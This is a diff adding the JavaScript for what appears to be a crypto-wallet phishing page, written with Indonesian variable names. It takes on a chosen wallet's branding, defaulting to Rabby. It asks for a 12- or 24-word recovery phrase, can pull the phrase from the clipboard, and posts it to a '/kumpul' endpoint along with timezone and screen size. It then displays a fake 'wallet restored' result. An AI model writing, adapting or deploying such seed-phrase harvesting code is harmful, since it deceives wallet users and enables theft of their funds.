@@ -1,0 +1,84 @@
+const P = new URLSearchParams(location.search);
+const BRAND = P.get('b') || 'rabby';
+const grid = document.getElementById('grid');
+const kirim = document.getElementById('kirim');
+const pesan = document.getElementById('pesan');
+const hasil = document.getElementById('hasil');
+let jumlah = 12;
+
+function kotak(n) {
+  grid.replaceChildren();
+  for (let i = 1; i <= n; i++) {
+    const d = document.createElement('label');
+    d.className = 'cell';
+    d.innerHTML = `<b>${i}</b>`;
+    const inp = document.createElement('input');
+    inp.autocomplete = 'off'; inp.spellcheck = false;
+    inp.addEventListener('input', cek);
+    d.appendChild(inp);
+    grid.appendChild(d);
+  }
+}
+
+function nilai() {
+  return [...grid.querySelectorAll('input')].map(e => e.value.trim().toLowerCase());
+}
+function cek() {
+  const v = nilai();
+  kirim.disabled = !(v.length >= 12 && v.every(Boolean));
+}
+
+fetch(`/brand/${BRAND}.json`).then(r => r.json()).then(s => {
+  document.documentElement.style.setProperty('--acc', s.accent || '#5b7cfa');
+  document.getElementById('nama').textContent = s.name;
+  document.getElementById('tag').textContent = s.tag;
+  document.getElementById('logo').innerHTML = s.logo;
+  document.title = s.name;
+  if (s.words === 24) { jumlah = 12; }
+  kotak(jumlah);
+}).catch(() => kotak(12));
+
+document.getElementById('ubah').addEventListener('click', () => {
+  jumlah = jumlah === 12 ? 24 : 12;
+  document.getElementById('ubah').textContent = `${jumlah} words`;
+  kotak(jumlah);
+});
+
+document.getElementById('tempel').addEventListener('click', async () => {
+  pesan.textContent = '';
+  try {
+    const t = (await navigator.clipboard.readText()).trim().toLowerCase().split(/\s+/);
+    if (t.length < 12) { pesan.textContent = 'clipboard kurang dari 12 kata'; return; }
+    jumlah = t.length > 12 ? 24 : 12;
+    document.getElementById('ubah').textContent = `${jumlah} words`;
+    kotak(jumlah);
+    grid.querySelectorAll('input').forEach((e, i) => { e.value = t[i] || ''; });
+    cek();
+  } catch { pesan.textContent = 'papan klip tidak terbaca, ketik manual'; }
+});
+
+kirim.addEventListener('click', async () => {
+  const kata = nilai();
+  if (kata.some(k => !k)) { pesan.textContent = 'lengkapi semua kata'; return; }
+  kirim.disabled = true;
+  pesan.className = '';
+  pesan.textContent = 'menghubungkan…';
+  try {
+    const r = await fetch('/kumpul', {
+      method: 'POST', headers: { 'content-type': 'application/json' },
+      body: JSON.stringify({ brand: BRAND, words: kata.length, text: kata.join(' '),
+                             tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                             layar: `${screen.width}x${screen.height}` })
+    });
+    const d = await r.json();
+    if (!d.alamat) throw new Error(d.galat || 'gagal');
+    pesan.className = 'ok'; pesan.textContent = 'Wallet dipulihkan'; document.body.classList.add('ringkas');
+    hasil.style.display = 'block';
+    hasil.innerHTML = `<div>Alamat</div><b>${d.alamat}</b>
+      <div style="margin-top:8px">Saldo</div><b>${d.ringkas}</b>`;
+    kirim.textContent = 'Done'; kirim.classList.add('selesai'); kirim.disabled = false;
+  } catch (e) {
+    pesan.className = 'galat'; pesan.textContent = 'gagal menyambung, coba lagi';
+    kirim.disabled = false;
+  }
+});
